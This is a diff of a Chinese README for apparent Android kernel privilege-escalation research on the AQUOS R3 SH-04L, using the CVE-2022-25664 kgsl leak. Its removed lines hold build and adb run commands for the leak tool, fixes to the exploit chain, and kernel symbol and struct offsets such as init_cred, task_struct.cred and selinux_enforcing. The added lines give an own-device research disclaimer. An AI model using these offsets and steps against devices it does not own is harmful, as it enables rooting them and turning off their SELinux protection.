+│           ├── offsets.h
+│           └── sh04l/target.h     SH-04L 常量（已修正 CFG_* 偏移）
+├── leak/                          CVE-2022-25664 kgsl 泄漏源码
+├── audit/                         已验证/已证伪结论与探针
+└── tools/find_kallsyms.py
 ```
 
 ---
 
-## 🔧 已修复的 8 个真实问题
+## ⚠️ 说明
 
-每一个都让运行时行为发生了**可观测变化**。
-
-| # | 问题 | 症状 → 修复后 |
-|---|---|---|
-| 1 | 漏 `-DUSE_SENDMSG_CARRIER=1` | 静默退回 pselect → 走 sendmsg |
-| 2 | `rb_erase` parent 颜色需红色 | 把 `target-8` 当树根遍历崩溃 → 跳过 rebalance |
-| 3 | `OWNER_SELF` 默认 `init_task` | 动全局 `pi_waiters` → 改 `empty_zero_page` |
-| 4 | `KSTACK_T_OFFSET` 0x190 → **0x140** | `T` 偏小 0x50 → `T == sp` |
-| 5 | `namelen` 128 覆盖 `x29` | 一写就崩 → `namelen=96` 不崩 |
-| 6 | `fake_lock` 在 `name[]` 越界 | 越界写 → 搬进 `ctl[]` |
-| 7 | `owner.pi_waiters` 不可控 | 定位到 `[550]` 早退 |
-| 8 | **`MM_STRUCT_SZ` 0x3c0 → 0x370** | 卡住 7 分钟 → 快速失败 |
-
-> 第 8 项是编译期实测的：`sizeof(struct mm_struct) = 0x370`（用设备真实 `.config`）。
-
----
-
-## 🚀 复现步骤
-
-### 环境
-
-| 项 | 值 |
-|---|---|
-| 设备 | AQUOS R3 SH-04L（SM8150 / Kars） |
-| 内核 | `4.14.190-perf #5 SMP PREEMPT Mon Apr 26 05:07:29 JST 2021` |
-| Android | 11 / build `03.00.01` |
-| SELinux | Enforcing |
-| 进程 | `uid=2000(shell)`，`/dev/kgsl-3d0` 0666 |
-
-### 编译
-
-```bash
-CC=~/android-ndk/android-ndk-r25c/toolchains/llvm/prebuilt/linux-x86_64/bin/aarch64-linux-android30-clang
-
-# kgsl 泄漏工具
-$CC -O3 -D_GNU_SOURCE=1 -DKERNEL_BRANCH=KERNEL_4 \
-  -include leak/src/android_compat.h -I leak/src \
-  -o kgsl25664-4 leak/src/adreno_kernel.c leak/src/adreno_cmd.c leak/src/kgsl_utils.c
-```
-
-### 运行
-
-```bash
-adb push kgsl25664-4 /data/local/tmp/kgslD
-adb shell chmod 755 /data/local/tmp/kgslD
-adb shell 'cd /data/local/tmp && MAX_TRIES=30 ./kgslD'
-```
-
----
-
-## ⚠️ 关键数据速查
-
-```
-# 镜像
-_text                       0xffffff8008080000
-符号数                      125,751
-
-# SH-04L vs 808SH 固定偏差（跨开机验证）
-SH04L_IMAGE_DELTA           -0x800
-
-# kgsl 锚点
-kgsl_syncsource_fence_ops   0x172a298
-kgsl_sync_fence_ops         0x172a250   （相差 0x48）
-
-# 关键符号偏移（808SH kallsyms，需经 SH04L_SYM 施加 delta）
-init_task                   0x259cb80
-init_cred                   0x25ade40
-selinux_enforcing           0x2822308   ← enforcing 在 +0（DISABLE=n, DEVELOP=y）
-ashmem_fops                 0x1796b08   ← 不是文档说的 0x1795308
-ashmem_misc                 0x26e10f8
-
-# 内核栈
-el0_svc                     0x3c80       （采样窗口）
-T = sp @ sys_* 入口         stack_base + 0x4000 - 0x140
-sendmsg address             T - 0x168
-futex waiter                T - 0x190
-
-# 4.14 结构体
-sizeof(mm_struct)           0x370   ← 实测量，非 0x3c0
-task_struct.cred            0x800
-task_struct.real_cred       0x7f8
-task_struct.pi_waiters      0x8d0
-task_struct.pi_blocked_on   0x8e8
-```
+- 本文档描述的是**技术研究与验证**过程；新链在 SH-04L / `4.14.190-perf #5` 上实测通过。
+- 设备重启后一切恢复（cred / SELinux 改动都在内存里）。
+- 每轮实验后请在干净开机状态运行；`--lsp` 现在会自行清理线程/子进程并正常退出。
+- **仅供自有设备的安全研究**，请勿用于他人设备。
 
 ---
 
@@ -491,13 +286,9 @@ task_struct.pi_blocked_on   0x8e8
 | 📦 **GhostLock** | [NebuSec/CyberMeowfia](https://github.com/NebuSec/CyberMeowfia)（Apache-2.0） |
 | 📦 **SH-04L 移植** | [BaicaiD/Star-sh04l](https://github.com/BaicaiD/Star-sh04l)（GPL-3.0） |
 | 📦 **4.14 参考** | [yijiacloud/GhostLock-OPPO-PCKM00](https://github.com/yijiacloud/GhostLock-OPPO-PCKM00)（Apache-2.0） |
-| ⚖️ **本仓库** | 研究记录，不含可用完整 exploit |
-
-> [!CAUTION]
-> **仅供自有设备的安全研究。** 内核提权会破坏设备完整性保护，
-> 可能导致变砖、丢数据、失去保修。请自行承担风险，**不要用于他人设备**。
+| ⚖️ **本仓库** | 研究记录，见 `LICENSE` |
 
 <div align="center">
 <br/>
-<sub>Made with 🔬 for AQUOS R3 SH-04L · 数据以 <code>docs/03-full-handoff.md</code> 为准</sub>
+<sub>Made with 🔬 for AQUOS R3 SH-04L · 新链细节以 <code>docs/11-lsp-chain.md</code> 为准</sub>
 </div>
